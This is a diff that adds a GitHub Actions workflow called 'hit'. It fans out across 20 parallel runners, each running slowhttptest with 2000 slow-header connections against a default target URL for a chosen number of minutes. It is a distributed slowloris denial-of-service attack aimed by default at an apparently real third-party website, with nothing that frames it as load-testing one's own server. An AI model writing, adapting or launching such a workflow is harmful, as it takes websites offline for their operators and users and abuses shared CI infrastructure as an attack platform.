@@ -1,1 +1,21 @@
-
+name: hit
+on:
+  workflow_dispatch:
+    inputs:
+      target:
+        default: 'https://saintfrancis.me/'
+      minutes:
+        default: '20'
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 360
+    strategy:
+      max-parallel: 20
+      matrix:
+        shard: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
+    steps:
+      - run: sudo apt-get update -qq && sudo apt-get install -y -qq slowhttptest
+      - run: |
+          ulimit -n 100000
+          timeout ${{ inputs.minutes }}m slowhttptest -c 2000 -H -i 10 -r 200 -t GET -u ${{ inputs.target }} -x 24 -p 3 || true
